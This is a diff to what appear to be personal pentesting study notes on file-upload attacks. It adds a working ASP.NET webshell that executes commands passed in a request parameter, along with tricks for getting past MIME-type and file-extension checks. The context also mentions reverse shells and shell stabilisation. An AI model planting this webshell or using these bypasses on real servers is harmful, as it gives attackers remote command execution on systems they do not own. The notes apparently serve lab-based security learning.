@@ -154,6 +154,22 @@ works with:
 - try .php7 and .phps instead
 - or, abuse case sensitivity.
 	- use .pHp or .pHtMl
+**aspx - aspnet web forms**
+- php file for microsoft web hosting offerings (ASP.NET)
+- webshell
+```
+using System.Diagnostics;
+
+ProcessStartInfo psi = new ProcessStartInfo();
+psi.FileName = "cmd.exe";
+psi.Arguments = "/c " + Request["cmd"];
+psi.RedirectStandardOutput = true;
+psi.UseShellExecute = false;
+Process p = Process.Start(psi);
+Response.Write(p.StandardOutput.ReadToEnd());
+
+```
+- bypass mimetype checks using repeater to alter content-type
 **powershell encoding one liner**
 - use linux powershell to generate a window rev shell using the script win_revshell_hash.sh
 - upload the backdoor and set the command to
@@ -185,7 +201,10 @@ works with:
 
 >takeaway
 >dedicated web servers often runs with root/admin privileges as develops want to prevents permission issues
->shell stablisation
+>shell stablisationi
+>curl -i (include) includes the header of the response 
 >python3 -c 'import pty; pty.spawn("/bin/bash")'
+>when a webshell script display as plain text when visited it means it cant execute
+>adding bytes of file header using echo -e -n to a file can change how a system read the file and bypass extension checks
 
 
